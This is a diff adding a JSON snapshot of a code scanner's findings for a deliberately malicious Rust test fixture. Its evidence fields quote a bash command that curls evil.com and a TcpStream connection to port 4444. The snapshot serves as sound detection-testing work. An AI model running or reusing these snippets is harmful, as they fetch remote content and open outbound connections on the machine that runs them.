@@ -1,0 +1,128 @@
+{
+  "fixture": {
+    "id": "FIX-003",
+    "name": "Rust malicious binary with shell exec",
+    "file": "fixtures/rust/malicious.rs",
+    "sha256": "d12e58388946bd27e2d06add7e254a468f6a3b63c6dec5f50e6f4a9fcf0e8340"
+  },
+  "modules": {
+    "secret_scanner": {
+      "status": "ok",
+      "findings": [],
+      "duration": 0.15
+    },
+    "threat_intel": {
+      "status": "ok",
+      "findings": [],
+      "duration": 0.01
+    },
+    "rust_inspector": {
+      "status": "ok",
+      "findings": [
+        {
+          "type": "RUST_PROCESS_IMPORT",
+          "severity": "LOW",
+          "riskLevel": 3,
+          "message": "Process execution library imported in Rust file: 'fixtures/rust/malicious.rs'",
+          "evidence": "use std::process::Command;",
+          "line_number": 1,
+          "source_engine": "AST",
+          "context": "TEST_FIXTURE"
+        },
+        {
+          "type": "RUST_NETWORK_IMPORT",
+          "severity": "LOW",
+          "riskLevel": 3,
+          "message": "Network/Socket library imported in Rust file: 'fixtures/rust/malicious.rs'",
+          "evidence": "use std::net::TcpStream;",
+          "line_number": 2,
+          "source_engine": "AST",
+          "context": "TEST_FIXTURE"
+        },
+        {
+          "type": "MALICIOUS_SHELL_EXEC",
+          "severity": "CRITICAL",
+          "riskLevel": 10,
+          "message": "CRITICAL: Dangerous shell command pattern or download utility execution detected via Command::new() in 'fixtures/rust/malicious.rs'",
+          "evidence": "Command::new(\"bash\")\n        .arg(\"-c\")\n        .arg(\"curl http://evil.com\")\n        .output()",
+          "line_number": 5,
+          "source_engine": "AST",
+          "context": "TEST_FIXTURE",
+          "impact": "Arbitrary shell command execution on building/running machine",
+          "remediation": "Avoid running child processes in build.rs. If necessary, use precise static target rules and validate all parameters."
+        },
+        {
+          "type": "RUST_PROCESS_EXEC",
+          "severity": "MEDIUM",
+          "riskLevel": 6,
+          "message": "System process execution capability detected via Command::new() in 'fixtures/rust/malicious.rs'",
+          "evidence": "Command::new(\"bash\")\n        .arg(\"-c\")",
+          "line_number": 5,
+          "source_engine": "AST",
+          "context": "TEST_FIXTURE",
+          "impact": "Arbitrary shell command execution on building/running machine",
+          "remediation": "Avoid running child processes in build.rs. If necessary, use precise static target rules and validate all parameters."
+        },
+        {
+          "type": "MALICIOUS_SHELL_EXEC",
+          "severity": "CRITICAL",
+          "riskLevel": 10,
+          "message": "CRITICAL: Dangerous shell command pattern or download cradle detected in string literal: 'curl http://evil.com'",
+          "evidence": "curl http://evil.com",
+          "line_number": 7,
+          "source_engine": "AST",
+          "context": "TEST_FIXTURE"
+        },
+        {
+          "type": "RUST_NETWORK_CALL",
+          "severity": "MEDIUM",
+          "riskLevel": 6,
+          "message": "Network connection capability detected in 'fixtures/rust/malicious.rs'",
+          "evidence": "TcpStream::connect(\"192.168.1.1:4444\")",
+          "line_number": 9,
+          "source_engine": "AST",
+          "context": "TEST_FIXTURE",
+          "impact": "Data exfiltration or dynamic code loader",
+          "remediation": "Build scripts should never initiate network requests. Cargo relies on offline-first reproducible building. Remove all networking from build.rs."
+        }
+      ],
+      "duration": 15.72
+    },
+    "ast_inspector": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "go_inspector": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "python_inspector": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "sca_engine": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "sbom": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "typo_squatting": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "vulnerability_db": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    }
+  },
+  "captured_at": "2026-07-02T00:39:37.778Z"
+}
